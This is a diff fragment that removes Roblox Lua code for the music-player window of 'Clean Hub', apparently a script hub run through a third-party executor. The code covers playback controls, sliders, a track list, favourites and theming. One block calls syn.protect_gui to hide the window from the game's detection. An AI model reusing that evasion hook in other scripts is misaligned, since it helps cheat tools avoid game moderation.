-			Text="RS",
-			Font=Enum.Font.GothamBlack,
-			TextSize=10,
-			TextXAlignment=Enum.TextXAlignment.Center,
-			TextTruncate=Enum.TextTruncate.None,
-			ZIndex=14,
-		})
-		local title=text(dock,{
-			Name="NowTitle",
-			Position=UDim2.fromOffset(88,14),
-			Size=UDim2.new(1,-100,0,20),
-			Text="Sin reproducción",
-			Font=Enum.Font.GothamBold,
-			TextSize=13,
-		})
-		local artist=text(dock,{Name="NowArtist",Position=UDim2.fromOffset(88,34),
-			Size=UDim2.new(1,-100,0,14),Text="Elige una canción",TextSize=10,TextColor3=DIM})
-		local status=new("Frame",dock,{
-			Position=UDim2.fromOffset(88,54),
-			Size=UDim2.fromOffset(112,16),
-			BackgroundColor3=C3(26,14,16),
-			BorderSizePixel=0,
-			ZIndex=11,
-		})
-		round(status)
-		local statusText=text(status,{
-			Name="StatusText",
-			Size=UDim2.fromScale(1,1),
-			Text="LISTO",
-			Font=Enum.Font.GothamBlack,
-			TextSize=8,
-			TextXAlignment=Enum.TextXAlignment.Center,
-			TextColor3=DIM,
-			ZIndex=12,
-		})
-		M.statusText=statusText
-		local function slider(owner,pos,size,knobSize)
-			local hit=new("TextButton",owner,{Position=pos,Size=size,Text="",BackgroundTransparency=1,
-				BorderSizePixel=0,AutoButtonColor=false,ZIndex=13})
-			hit:SetAttribute("NoPressAnimation",true)
-			local track=new("Frame",hit,{
-				AnchorPoint=Vector2.new(0,0.5),
-				Position=UDim2.new(0,0,0.5,0),
-				Size=UDim2.new(1,0,0,4),
-				BackgroundColor3=white,
-				BackgroundTransparency=0.82,
-				BorderSizePixel=0,
-				ZIndex=13,
-			})
-			round(track)
-			local fill=new("Frame",track,
-				{Size=UDim2.fromScale(0,1),BackgroundColor3=white,BorderSizePixel=0,ZIndex=14})
-			round(fill)
-			local fillGrad=new("UIGradient",fill,{})
-			local knob=new("Frame",track,{
-				AnchorPoint=Vector2.new(0.5,0.5),
-				Position=UDim2.new(0,0,0.5,0),
-				Size=UDim2.fromOffset(knobSize,knobSize),
-				BackgroundColor3=white,
-				BorderSizePixel=0,
-				ZIndex=15,
-			})
-			round(knob)
-			local knobStroke=new("UIStroke",knob,{Thickness=2,Transparency=0})
-			return hit,fill,knob,fillGrad,knobStroke
-		end
-		local seek,seekFill,seekKnob,seekGrad,seekKnobStroke=
-			slider(dock,UDim2.fromOffset(12,82),UDim2.new(1,-24,0,18),11)
-		seek.Name="Seek"
-		local timeLeft=text(dock,{
-			Position=UDim2.fromOffset(12,100),
-			Size=UDim2.fromOffset(60,12),
-			Text="0:00",
-			TextSize=9,
-			TextColor3=DIM,
-			Font=Enum.Font.GothamBold,
-		})
-		local timeRight=text(dock,{
-			Position=UDim2.new(1,-72,0,100),
-			Size=UDim2.fromOffset(60,12),
-			Text="0:00",
-			TextSize=9,
-			TextColor3=DIM,
-			Font=Enum.Font.GothamBold,
-			TextXAlignment=Enum.TextXAlignment.Right,
-		})
-		local function iconButton(pos,size)
-			local b=new("TextButton",dock,{
-				AnchorPoint=Vector2.new(0.5,0.5),
-				Position=pos,
-				Size=size,
-				Text="",
-				BackgroundColor3=white,
-				BackgroundTransparency=0.92,
-				BorderSizePixel=0,
-				AutoButtonColor=false,
-				ZIndex=12,
-			})
-			round(b)
-			b.MouseEnter:Connect(function()
-				TweenS:Create(b,TweenInfo.new(0.12),{BackgroundTransparency=0.8}):Play()
-			end)
-			b.MouseLeave:Connect(function()
-				TweenS:Create(b,TweenInfo.new(0.12),{BackgroundTransparency=0.92}):Play()
-			end)
-			return b
-		end
-		local prevBtn=iconButton(UDim2.new(0.5,-58,0,136),UDim2.fromOffset(34,34))
-		prevBtn.Name="Prev"
-		skipGlyph(prevBtn,-1)
-		prevBtn.Activated:Connect(function()
-			pop(prevBtn)
-			M.step(-1)
-		end)
-		local nextBtn=iconButton(UDim2.new(0.5,58,0,136),UDim2.fromOffset(34,34))
-		nextBtn.Name="Next"
-		skipGlyph(nextBtn,1)
-		nextBtn.Activated:Connect(function()
-			pop(nextBtn)
-			M.step(1)
-		end)
-		local playBtn=new("TextButton",dock,{
-			Name="PlayPause",
-			AnchorPoint=Vector2.new(0.5,0.5),
-			Position=UDim2.new(0.5,0,0,136),
-			Size=UDim2.fromOffset(46,46),
-			Text="",
-			BackgroundColor3=PLAY_BG,
-			BorderSizePixel=0,
-			AutoButtonColor=false,
-			ZIndex=12,
-		})
-		round(playBtn)
-		local playRing=new("UIStroke",playBtn,
-			{ApplyStrokeMode=Enum.ApplyStrokeMode.Border,Thickness=2.5,Transparency=0.3})
-		local playGlyph=new("Frame",playBtn,{
-			Name="PlayGlyph",
-			AnchorPoint=Vector2.new(0.5,0.5),
-			Position=UDim2.new(0.5,2,0.5,0),
-			Size=UDim2.fromOffset(14,16),
-			BackgroundColor3=ICON_DARK,
-			BorderSizePixel=0,
-			ClipsDescendants=true,
-			ZIndex=13,
-		})
-		do
-			local gw,gh,L=14,16,40
-			local alpha=math.atan2(gh/2,gw)
-			local deg,sa,ca=math.deg(alpha),math.sin(alpha),math.cos(alpha)
-			for _,sign in ipairs({-1,1})do
-				local my=sign==-1 and gh/4 or gh*0.75
-				local cx,cy=gw/2+sa*L/2,my+(sign==-1 and-ca or ca)*L/2
-				new("Frame",playGlyph,{
-					Name="PlayMask",
-					AnchorPoint=Vector2.new(0.5,0.5),
-					Position=UDim2.fromOffset(math.floor(cx+0.5),math.floor(cy+0.5)),
-					Size=UDim2.fromOffset(L,L),
-					Rotation=sign==-1 and deg or-deg,
-					BackgroundColor3=PLAY_BG,
-					BorderSizePixel=0,
-					ZIndex=14,
-				})
-			end
-		end
-		local pauseGlyph=new("Frame",playBtn,{
-			Name="PauseGlyph",
-			AnchorPoint=Vector2.new(0.5,0.5),
-			Position=UDim2.fromScale(0.5,0.5),
-			Size=UDim2.fromOffset(12,15),
-			BackgroundTransparency=1,
-			ZIndex=13,
-			Visible=false,
-		})
-		for _,x in ipairs({0,8})do
-			local pb=new("Frame",pauseGlyph,{
-				Position=UDim2.fromOffset(x,0),
-				Size=UDim2.fromOffset(4,15),
-				BackgroundColor3=ICON_DARK,
-				BorderSizePixel=0,
-				ZIndex=13,
-			})
-			round(pb,2)
-		end
-		local loadGlyph=new("Frame",playBtn,{
-			Name="LoadGlyph",
-			AnchorPoint=Vector2.new(0.5,0.5),
-			Position=UDim2.fromScale(0.5,0.5),
-			Size=UDim2.fromOffset(16,4),
-			BackgroundTransparency=1,
-			ZIndex=13,
-			Visible=false,
-		})
-		local loadDots={}
-		for i=1,3 do
-			local d=new("Frame",loadGlyph,{
-				Position=UDim2.fromOffset((i-1)*6,0),
-				Size=UDim2.fromOffset(4,4),
-				BackgroundColor3=ICON_DARK,
-				BorderSizePixel=0,
-				ZIndex=13,
-			})
-			round(d)
-			loadDots[i]=d
-		end
-		playBtn.Activated:Connect(function()
-			pop(playBtn)
-			M.toggle()
-		end)
-		M.playButton=playBtn
-		local likeBtn=iconButton(UDim2.new(1,-28,0,136),UDim2.fromOffset(34,34))
-		likeBtn.Name="Like"
-		local likeIcon=heartGlyph(likeBtn,MUTED)
-		likeBtn.Activated:Connect(function()
-			if M.current then
-				pop(likeIcon)
-				M.like(M.current)
-			end
-		end)
-		local volIcon=new("Frame",dock,
-			{Position=UDim2.fromOffset(12,130),Size=UDim2.fromOffset(13,11),BackgroundTransparency=1,ZIndex=12})
-		local volBars={}
-		for i=1,3 do
-			local b=new("Frame",volIcon,{
-				AnchorPoint=Vector2.new(0,1),
-				Position=UDim2.new(0,(i-1)*5,1,0),
-				Size=UDim2.fromOffset(3,2+i*3),
-				BackgroundColor3=W,
-				BorderSizePixel=0,
-				ZIndex=12,
-			})
-			round(b,1)
-			volBars[i]=b
-		end
-		local volume,volumeFill,volumeKnob,volumeGrad,volumeKnobStroke=
-			slider(dock,UDim2.fromOffset(30,127),UDim2.fromOffset(52,18),9)
-		volume.Name="Volume"
-		local dragging,activePointer
-		local function adjust(hit,input)
-			local fraction=math.clamp((input.Position.X-hit.AbsolutePosition.X)/math.max(1,hit.AbsoluteSize.X),0,1)
-			if hit==volume then
-				M.volume,M.sound.Volume=fraction,fraction
-				volumeFill.Size=UDim2.fromScale(fraction,1)
-				volumeKnob.Position=UDim2.new(fraction,0,0.5,0)
-			elseif M.sound.TimeLength>0 then
-				M.sound.TimePosition=M.sound.TimeLength*fraction
-				seekFill.Size=UDim2.fromScale(fraction,1)
-				seekKnob.Position=UDim2.new(fraction,0,0.5,0)
-			end
-		end
-		for _,hit in ipairs({seek,volume})do
-			hit.InputBegan:Connect(function(input)
-				if input.UserInputType==Enum.UserInputType.Touch
-					or input.UserInputType==Enum.UserInputType.MouseButton1 then
-					dragging,activePointer=hit,input
-					adjust(hit,input)
-				end
-			end)
-		end
-		listen(UIS.InputChanged,function(input)
-			if dragging and(input==activePointer or input.UserInputType==Enum.UserInputType.MouseMovement)then
-				adjust(dragging,input)
-			end
-		end)
-		listen(UIS.InputEnded,function(input)
-			if dragging and(input==activePointer or input.UserInputType==Enum.UserInputType.MouseButton1)then
-				if dragging==volume then
-					save()
-				end
-				dragging,activePointer=nil,nil
-			end
-		end)
-		local function clock(value)
-			value=math.max(0,math.floor(value or 0))
-			return string.format("%d:%02d",math.floor(value/60),value%60)
-		end
-		M.rowRefs={}
-		function M.sync()
-			if not M.alive or not root.Parent then
-				return
-			end
-			local c=uiVisual.theme()
-			local light=uiVisual.isLight(c)
-			local cur=M.current
-			local playing=M.sound.Playing and not M.loading
-			title.Text=cur and tostring(cur.name or"")or"Sin reproducción"
-			artist.Text=cur and tostring(cur.artist or"")or"Elige una canción de la lista"
-			local len,pos=M.sound.TimeLength,M.sound.TimePosition
-			timeLeft.Text=clock(pos)
-			timeRight.Text=clock(len)
-			playGlyph.Visible=not M.loading and not M.sound.Playing
-			pauseGlyph.Visible=(not M.loading)and M.sound.Playing
-			loadGlyph.Visible=M.loading==true
-			if M.loading then
-				statusText.Text="CARGANDO..."
-			elseif M.sound.Playing then
-				statusText.Text="NOW PLAYING"
-			elseif cur then
-				statusText.Text="EN PAUSA"
-			else
-				statusText.Text="LISTO"
-			end
-			status.BackgroundColor3=playing and c or C3(26,14,16)
-			statusText.TextColor3=playing and(light and ICON_DARK or white)or DIM
-			paint(likeIcon,(cur and M.favorites[cur.id])and(light and white or c)or MUTED)
-			volumeFill.Size=UDim2.fromScale(M.volume,1)
-			volumeKnob.Position=UDim2.new(M.volume,0,0.5,0)
-			for i,b in ipairs(volBars)do
-				b.BackgroundTransparency=(M.volume>(i-1)/3+0.01)and 0 or 0.72
-			end
-			if dragging~=seek then
-				local frac=len>0 and math.clamp(pos/len,0,1)or 0
-				seekFill.Size=UDim2.fromScale(frac,1)
-				seekKnob.Position=UDim2.new(frac,0,0.5,0)
-			end
-			for _,ref in ipairs(M.rowRefs)do
-				if ref.row.Parent then
-					local isCur=cur~=nil and cur.key==ref.track.key
-					ref.index.Visible=not isCur
-					ref.eq.Visible=isCur
-					ref.stroke.Color=isCur and c:Lerp(white,0.2)or c:Lerp(black,0.3)
-					ref.stroke.Transparency=isCur and 0.12 or 0.62
-					ref.accent.BackgroundColor3=isCur and c or c:Lerp(black,0.45)
-					ref.name.TextColor3=isCur and(light and white or c:Lerp(white,0.4))or W
-					paint(ref.heart,M.favorites[ref.track.id]and(light and white or c)or MUTED)
-				end
-			end
-		end
-		function M.render()
-			if not M.alive or not root.Parent then
-				return
-			end
-			M.rowRefs={}
-			for _,child in ipairs(list:GetChildren())do
-				if child:IsA("GuiObject")then
-					child:Destroy()
-				end
-			end
-			local c=uiVisual.theme()
-			local light=uiVisual.isLight(c)
-			local liked=M.catalog()
-			local onLikes=M.mode=="likes"
-			tabLabels.likes.Text="LIKES  "..tostring(#liked)
-			TweenS:Create(tabPill,TweenInfo.new(0.22,Enum.EasingStyle.Quint,Enum.EasingDirection.Out),
-				{Position=onLikes and UDim2.new(0.5,1,0,3)or UDim2.fromOffset(3,3)}):Play()
-			local activeText=light and ICON_DARK or white
-			tabLabels.search.TextColor3=onLikes and DIM or activeText
-			tabLabels.likes.TextColor3=onLikes and activeText or DIM
-			local tracks=onLikes and liked or M.results
-			for index,track in ipairs(tracks)do
-				local t=track
-				local row=new("Frame",list,{
-					Name="Track",
-					Size=UDim2.new(1,0,0,46),
-					BackgroundColor3=c:Lerp(black,0.86),
-					BackgroundTransparency=0.2,
-					BorderSizePixel=0,
-					LayoutOrder=index,
-					ZIndex=9,
-				})
-				round(row,10)
-				new("UIGradient",row,{
-					Color=ColorSequence.new(c:Lerp(black,0.66),c:Lerp(black,0.93)),
-					Transparency=NumberSequence.new({NumberSequenceKeypoint.new(0,0),NumberSequenceKeypoint.new(1,0.3)}),
-				})
-				local rs=new("UIStroke",row,{Color=c:Lerp(black,0.3),Transparency=0.62,Thickness=1})
-				local accent=new("Frame",row,{
-					AnchorPoint=Vector2.new(0.5,0.5),
-					Position=UDim2.new(0,7,0.5,0),
-					Size=UDim2.fromOffset(3,26),
-					Rotation=14,
-					BackgroundColor3=c:Lerp(black,0.45),
-					BorderSizePixel=0,
-					ZIndex=10,
-				})
-				local idx=text(row,{
-					Position=UDim2.fromOffset(14,0),
-					Size=UDim2.fromOffset(26,46),
-					Text=string.format("%02d",index),
-					Font=Enum.Font.GothamBlack,
-					TextSize=11,
-					TextColor3=DIM,
-					TextXAlignment=Enum.TextXAlignment.Center,
-					ZIndex=10,
-				})
-				local eq=new("Frame",row,{
-					Position=UDim2.fromOffset(20,16),
-					Size=UDim2.fromOffset(13,14),
-					BackgroundTransparency=1,
-					ZIndex=10,
-					Visible=false,
-				})
-				local bars={}
-				for i=1,3 do
-					local b=new("Frame",eq,{
-						AnchorPoint=Vector2.new(0,1),
-						Position=UDim2.new(0,(i-1)*5,1,0),
-						Size=UDim2.fromOffset(3,4+i*3),
-						BackgroundColor3=light and white or c,
-						BorderSizePixel=0,
-						ZIndex=11,
-					})
-					round(b,1)
-					bars[i]=b
-				end
-				local nameL=text(row,{
-					Name="TrackName",
-					Position=UDim2.fromOffset(46,6),
-					Size=UDim2.new(1,-92,0,18),
-					Text=tostring(t.name or""),
-					Font=Enum.Font.GothamBold,
-					TextSize=12,
-					ZIndex=10,
-				})
-				text(row,{
-					Position=UDim2.fromOffset(46,25),
-					Size=UDim2.new(1,-92,0,14),
-					Text=tostring(t.artist or""),
-					TextSize=10,
-					TextColor3=DIM,
-					ZIndex=10,
-				})
-				local hit=hitButton(row,{Name="PlayTrack",Size=UDim2.new(1,-44,1,0),ZIndex=12})
-				hit.Activated:Connect(function()
-					if M.current and M.current.key==t.key then
-						M.toggle()
-					else
-						M.play(t,tracks)
-					end
-				end)
-				hit.MouseEnter:Connect(function()
-					TweenS:Create(row,TweenInfo.new(0.12),{BackgroundTransparency=0.04}):Play()
-				end)
-				hit.MouseLeave:Connect(function()
-					TweenS:Create(row,TweenInfo.new(0.12),{BackgroundTransparency=0.2}):Play()
-				end)
-				local heartBtn=hitButton(row,{
-					Name="LikeTrack",
-					AnchorPoint=Vector2.new(1,0.5),
-					Position=UDim2.new(1,-6,0.5,0),
-					Size=UDim2.fromOffset(34,34),
-					ZIndex=12,
-				})
-				local heartIcon=heartGlyph(heartBtn,MUTED)
-				heartBtn.Activated:Connect(function()
-					M.like(t)
-				end)
-				M.rowRefs[#M.rowRefs+1]={row=row,track=t,index=idx,eq=eq,bars=bars,stroke=rs,
-					accent=accent,name=nameL,heart=heartIcon}
-			end
-			if#tracks==0 then
-				local empty=new("Frame",list,
-					{Name="Empty",Size=UDim2.new(1,0,0,140),BackgroundTransparency=1,LayoutOrder=1,ZIndex=9})
-				text(empty,{
-					Position=UDim2.fromOffset(0,6),
-					Size=UDim2.new(1,0,0,72),
-					Text=">_",
-					Font=Enum.Font.GothamBlack,
-					TextSize=54,
-					TextColor3=c:Lerp(white,0.2),
-					TextTransparency=0.78,
-					TextXAlignment=Enum.TextXAlignment.Center,
-					TextTruncate=Enum.TextTruncate.None,
-					ZIndex=9,
-				})
-				text(empty,{
-					Name="EmptyText",
-					Position=UDim2.fromOffset(16,82),
-					Size=UDim2.new(1,-32,0,40),
-					Text=onLikes and"Tus canciones favoritas aparecerán aquí."
-						or"Busca una canción, pega un enlace MP3 o un ID de audio.",
-					TextSize=11,
-					TextColor3=DIM,
-					TextXAlignment=Enum.TextXAlignment.Center,
-					TextWrapped=true,
-					TextTruncate=Enum.TextTruncate.None,
-					ZIndex=10,
-				})
-			end
-			M.sync()
-		end
-		function M.layout()
-			list.Size=UDim2.new(1,0,1,-274)
-		end
-		function M.refresh()
-			M.scan()
-			M.render()
-		end
-		local animT=0
-		listen(RunService.Heartbeat,function(dt)
-			animT=animT+dt
-			local playing=M.sound and M.sound.Playing and not M.loading
-			local eqBars=uiVisual.settingsEq
-			if eqBars then
-				for i,b in ipairs(eqBars)do
-					if b.Parent then
-						local hgt=playing and math.floor(4+8*math.abs(math.sin(animT*(2.6+i*0.9)+i*1.7)))
-							or(2+i*3)
-						b.Size=UDim2.fromOffset(3,math.min(hgt,12))
-					end
-				end
-			end
-			if not root.Parent or not(uiVisual.musicScreen and uiVisual.musicScreen.Enabled)then
-				return
-			end
-			if playing then
-				disc.Rotation=(disc.Rotation+dt*70)%360
-			end
-			local border=uiVisual.musicBorderGradient
-			if border and border.Parent then
-				border.Rotation=(animT*50)%360
-			end
-			local scan=uiVisual.musicScanline
-			if scan and scan.Parent then
-				scan.Position=UDim2.new(0,0,(animT*0.28)%1.2-0.1,0)
-			end
-			playRing.Transparency=playing and(0.1+0.4*(math.sin(animT*3.2)+1)/2)or 0.45
-			if M.loading then
-				for i,d in ipairs(loadDots)do
-					d.BackgroundTransparency=0.65*(math.sin(animT*6-i)+1)/2
-				end
-			end
-			for _,ref in ipairs(M.rowRefs)do
-				if ref.eq.Visible then
-					for i,b in ipairs(ref.bars)do
-						local hgt=playing and math.floor(4+10*math.abs(math.sin(animT*(3+i*1.1)+i*2)))
-							or(3+i*3)
-						b.Size=UDim2.fromOffset(3,hgt)
-					end
-				end
-			end
-		end)
-		local elapsed=0
-		listen(RunService.Heartbeat,function(dt)
-			elapsed=elapsed+dt
-			if elapsed<0.25 then
-				return
-			end
-			elapsed=0
-			if root.Parent and parent.Visible and(not uiVisual.musicScreen or uiVisual.musicScreen.Enabled)then
-				M.sync()
-			end
-		end)
-		listen(root.Destroying,M.cleanup)
-		M.layout()
-		uiVisual.onTheme(function(c,light)
-			if not root.Parent then
-				return
-			end
-			local onAccent=light and ICON_DARK or white
-			search.BackgroundColor3=c:Lerp(black,0.88)
-			searchStroke.Color=c:Lerp(white,0.15)
-			searchBtnGrad.Color=ColorSequence.new(c:Lerp(white,0.3),c:Lerp(black,0.3))
-			glassStroke.Color=onAccent
-			glassHandle.BackgroundColor3=onAccent
-			tabBar.BackgroundColor3=c:Lerp(black,0.88)
-			tabStroke.Color=c:Lerp(black,0.2)
-			tabPillGrad.Color=ColorSequence.new(c:Lerp(white,0.25),c:Lerp(black,0.25))
-			list.ScrollBarImageColor3=c
-			dock.BackgroundColor3=c:Lerp(black,0.86)
-			dockGrad.Color=ColorSequence.new(c:Lerp(black,0.55),c:Lerp(black,0.93))
-			dockStroke.Color=c:Lerp(white,0.15)
-			for _,sl in ipairs(dockSlashes)do
-				sl.BackgroundColor3=c
-			end
-			discStroke.Color=c
-			discLabelGrad.Color=ColorSequence.new(c:Lerp(white,0.3),c:Lerp(black,0.3))
-			discMark.TextColor3=onAccent
-			seekGrad.Color=ColorSequence.new(c:Lerp(white,0.35),c)
-			volumeGrad.Color=ColorSequence.new(c:Lerp(white,0.35),c)
-			seekKnobStroke.Color=c
-			volumeKnobStroke.Color=c
-			playRing.Color=c
-			for _,b in ipairs(volBars)do
-				b.BackgroundColor3=light and white or c:Lerp(white,0.2)
-			end
-			M.render()
-		end)
-	end
-	local windowConnections={}
-	local musicScreen=Instance.new("ScreenGui")
-	musicScreen.Name="CleanHubMusic"
-	musicScreen.ResetOnSpawn=false
-	musicScreen.IgnoreGuiInset=true
-	musicScreen.DisplayOrder=gui.DisplayOrder+20
-	musicScreen.Enabled=false
-	musicScreen.ZIndexBehavior=Enum.ZIndexBehavior.Sibling
-	pcall(function()
-		if syn and syn.protect_gui then
-			syn.protect_gui(musicScreen)
-		end
-	end)
-	musicScreen.Parent=gui.Parent
-	uiVisual.musicScreen=musicScreen
-	Music.screen=musicScreen
-	local window=Instance.new("Frame",musicScreen)
-	window.Name="MusicWindow"
-	window.Size,window.Position=UDim2.fromOffset(352,500),UDim2.fromOffset(20,20)
-	window.BackgroundColor3,window.BorderSizePixel=C3(6,4,5),0
-	window.ClipsDescendants,window.Active=true,true
-	window.BackgroundTransparency=0
-	Music.window=window
-	local musicBackground=Instance.new("ImageLabel",window)
-	musicBackground.Name="SelectedBackground"
-	musicBackground.Size=UDim2.fromScale(1,1)
-	musicBackground.Position=UDim2.fromScale(0,0)
-	musicBackground.BackgroundTransparency=1
-	musicBackground.ImageTransparency=1
-	musicBackground.ScaleType=Enum.ScaleType.Crop
-	musicBackground.ZIndex=1
-	Instance.new("UICorner",musicBackground).CornerRadius=UDim.new(0,16)
-	local musicShade=Instance.new("Frame",window)
-	musicShade.Name="SelectedBackgroundShade"
-	musicShade.Size=UDim2.fromScale(1,1)
-	musicShade.BackgroundColor3=C3(0,0,0)
-	musicShade.BackgroundTransparency=0
-	musicShade.BorderSizePixel=0
-	musicShade.ZIndex=2
-	Instance.new("UICorner",musicShade).CornerRadius=UDim.new(0,16)
-	local musicShadeGrad=Instance.new("UIGradient",musicShade)
-	musicShadeGrad.Rotation=90
-	musicShadeGrad.Transparency=NumberSequence.new({
-		NumberSequenceKeypoint.new(0,0.42),
-		NumberSequenceKeypoint.new(0.45,0.62),
-		NumberSequenceKeypoint.new(1,0.32),
-	})
-	local musicTint=Instance.new("Frame",window)
-	musicTint.Name="MusicTint"
-	musicTint.Size=UDim2.fromScale(1,1)
-	musicTint.BorderSizePixel=0
-	musicTint.ZIndex=2
-	Instance.new("UICorner",musicTint).CornerRadius=UDim.new(0,16)
-	local musicTintGrad=Instance.new("UIGradient",musicTint)
-	musicTintGrad.Rotation=35
-	musicTintGrad.Transparency=NumberSequence.new({
-		NumberSequenceKeypoint.new(0,0.6),
-		NumberSequenceKeypoint.new(0.5,0.92),
-		NumberSequenceKeypoint.new(1,0.7),
-	})
-	local musicSlashes={}
-	for _,sp in ipairs({{0.56,3,0.8},{0.62,10,0.9},{0.67,2,0.82},{0.78,2,0.85},{0.83,7,0.92}})do
-		local sl=Instance.new("Frame",window)
-		sl.Name="MusicSlash"
-		sl.AnchorPoint=Vector2.new(0.5,0)
-		sl.Size=UDim2.fromOffset(sp[2],120)
-		sl.Position=UDim2.new(sp[1],0,0,-40)
-		sl.Rotation=22
-		sl.BackgroundTransparency=sp[3]
-		sl.BorderSizePixel=0
-		sl.ZIndex=3
-		local slg=Instance.new("UIGradient",sl)
-		slg.Rotation=90
-		slg.Transparency=NumberSequence.new({NumberSequenceKeypoint.new(0,1),NumberSequenceKeypoint.new(0.5,0),
-			NumberSequenceKeypoint.new(1,1)})
-		musicSlashes[#musicSlashes+1]=sl
-	end
-	local scanline=Instance.new("Frame",window)
-	scanline.Name="MusicScanline"
-	scanline.Size=UDim2.new(1,0,0,2)
-	scanline.BackgroundColor3=RED
-	scanline.BackgroundTransparency=0.8
-	scanline.BorderSizePixel=0
-	scanline.ZIndex=3
-	local scanGrad=Instance.new("UIGradient",scanline)
-	scanGrad.Transparency=NumberSequence.new({NumberSequenceKeypoint.new(0,1),NumberSequenceKeypoint.new(0.5,0),
-		NumberSequenceKeypoint.new(1,1)})
-	uiVisual.musicScanline=scanline
-	local function syncMusicBackground()
-		if not musicBackground.Parent or not bgImage then
-			return
-		end
-		local image=bgImage.Image
-		local visible=type(image)=="string"and image~=""and image~="rbxassetid://0"
-		musicBackground.Image=visible and image or""
-		musicBackground.Visible=visible
-		musicBackground.ImageTransparency=visible and 0.32 or 1
-	end
-	syncMusicBackground()
-	if bgImage then
-		table.insert(windowConnections,bgImage:GetPropertyChangedSignal("Image"):Connect(syncMusicBackground))
-	end
-	Instance.new("UICorner",window).CornerRadius=UDim.new(0,16)
-	local outline=Instance.new("UIStroke",window)
-	outline.Name="MusicNeonBorder"
-	outline.Color,outline.Transparency,outline.Thickness=Color3.new(1,1,1),0,2.2
-	outline.ApplyStrokeMode=Enum.ApplyStrokeMode.Border
-	local outlineGrad=Instance.new("UIGradient",outline)
-	uiVisual.musicBorderGradient=outlineGrad
-	local scale=Instance.new("UIScale",window)
-	local viewportConnection
-	local function fitMusic()
-		if not window.Parent then
-			return
-		end
-		local cam=workspace.CurrentCamera
-		local vp=cam and cam.ViewportSize or Vector2.new(1920,1080)
-		scale.Scale=math.min(1,math.max(0.2,(vp.X-16)/352),math.max(0.2,(vp.Y-16)/500))
-		local pos=window.AbsolutePosition
-		window.Position=UDim2.fromOffset(
-			math.clamp(pos.X,8,math.max(8,vp.X-352*scale.Scale-8)),
-			math.clamp(pos.Y,8,math.max(8,vp.Y-500*scale.Scale-8))
-		)
-	end
-	local function hookMusicCamera()
-		if viewportConnection then
-			viewportConnection:Disconnect()
-		end
-		local cam=workspace.CurrentCamera
-		if cam then
-			viewportConnection=cam:GetPropertyChangedSignal("ViewportSize"):Connect(fitMusic)
-		end
-		fitMusic()
-	end
-	table.insert(windowConnections,workspace:GetPropertyChangedSignal("CurrentCamera"):Connect(hookMusicCamera))
-	hookMusicCamera()
-	local opened=false
-	uiVisual.openMusic=function()
-		musicScreen.Enabled=true
-		fitMusic()
-		if not opened then
-			opened=true
-			local cam=workspace.CurrentCamera
-			local vp=cam and cam.ViewportSize or Vector2.new(1920,1080)
-			window.Position=UDim2.fromOffset(math.max(8,(vp.X-352*scale.Scale)/2),
-				math.max(8,(vp.Y-500*scale.Scale)/2))
-		end
-		pcall(uiVisual.applyTheme)
-		if uiVisual.music and uiVisual.music.sync then
-			uiVisual.music.sync()
-		end
-	end
-	uiVisual.closeMusic=function()
-		musicScreen.Enabled=false
-	end
-	local handle=Instance.new("TextButton",window)
-	handle.Name="MusicDragHandle"
-	handle.Size=UDim2.new(1,-48,0,46)
-	handle.BackgroundTransparency,handle.Text=1,""
-	handle.AutoButtonColor,handle.ZIndex=false,5
-	local badge=Instance.new("Frame",handle)
-	badge.Name="MusicBadge"
-	badge.AnchorPoint=Vector2.new(0.5,0.5)
-	badge.Position=UDim2.fromOffset(26,23)
-	badge.Size=UDim2.fromOffset(22,22)
-	badge.Rotation=45
-	badge.BackgroundColor3=Color3.new(1,1,1)
-	badge.BorderSizePixel=0
-	badge.ZIndex=6
-	Instance.new("UICorner",badge).CornerRadius=UDim.new(0,6)
-	local badgeGrad=Instance.new("UIGradient",badge)
-	badgeGrad.Rotation=45
-	local badgeStroke=Instance.new("UIStroke",badge)
-	badgeStroke.Color,badgeStroke.Thickness,badgeStroke.Transparency=Color3.new(1,1,1),1,0.1
-	local badgeMark=Instance.new("TextLabel",handle)
-	badgeMark.Name="MusicBadgeMark"
-	badgeMark.AnchorPoint=Vector2.new(0.5,0.5)
-	badgeMark.Position=UDim2.fromOffset(26,23)
-	badgeMark.Size=UDim2.fromOffset(28,28)
-	badgeMark.BackgroundTransparency=1
-	badgeMark.Text=">_"
-	badgeMark.Font=Enum.Font.Code
-	badgeMark.TextSize=13
-	badgeMark.ZIndex=7
-	local title=Instance.new("TextLabel",handle)
-	title.Name="MusicTitle"
-	title.Position,title.Size=UDim2.fromOffset(48,8),UDim2.new(1,-56,0,18)
-	title.BackgroundTransparency=1
-	title.RichText=true
-	title.Text='CLEAN <font color="#FF2233">HUB</font>'
-	title.Font,title.TextSize=Enum.Font.GothamBlack,15
-	title.TextColor3=Color3.new(1,1,1)
-	title.TextXAlignment,title.ZIndex=Enum.TextXAlignment.Left,6
-	local headerSub=Instance.new("TextLabel",handle)
-	headerSub.Name="MusicSubtitle"
-	headerSub.Position,headerSub.Size=UDim2.fromOffset(48,26),UDim2.new(1,-56,0,12)
-	headerSub.BackgroundTransparency=1
-	headerSub.Text="root@cleanhub:~$ music_player"
-	headerSub.Font,headerSub.TextSize=Enum.Font.Code,10
-	headerSub.TextXAlignment,headerSub.ZIndex=Enum.TextXAlignment.Left,6
-	local close=Instance.new("TextButton",window)
-	close.Name="CloseMusic"
-	close.Size,close.Position=UDim2.fromOffset(30,30),UDim2.new(1,-40,0,8)
-	close.BackgroundColor3,close.BorderSizePixel=C3(14,8,9),0
-	close.BackgroundTransparency=0.15
-	close.Text=""
-	close.AutoButtonColor,close.ZIndex=false,8
-	Instance.new("UICorner",close).CornerRadius=UDim.new(0,10)
-	local closeStroke=Instance.new("UIStroke",close)
-	closeStroke.ApplyStrokeMode=Enum.ApplyStrokeMode.Border
-	closeStroke.Thickness,closeStroke.Transparency=1.2,0.35
-	for _,r in ipairs({45,-45})do
-		local xb=Instance.new("Frame",close)
-		xb.AnchorPoint=Vector2.new(0.5,0.5)
-		xb.Position=UDim2.fromScale(0.5,0.5)
-		xb.Size=UDim2.fromOffset(14,3)
-		xb.Rotation=r
-		xb.BackgroundColor3=Color3.new(1,1,1)
-		xb.BorderSizePixel=0
-		xb.ZIndex=9
-		Instance.new("UICorner",xb).CornerRadius=UDim.new(1,0)
-	end
-	close.MouseEnter:Connect(function()
-		close.BackgroundColor3=uiVisual.theme():Lerp(Color3.new(0,0,0),0.35)
-	end)
-	close.MouseLeave:Connect(function()
-		close.BackgroundColor3=C3(14,8,9)
-	end)
-	close.Activated:Connect(uiVisual.closeMusic)
-	local dragging,pointer,start,origin
-	handle.InputBegan:Connect(function(input)
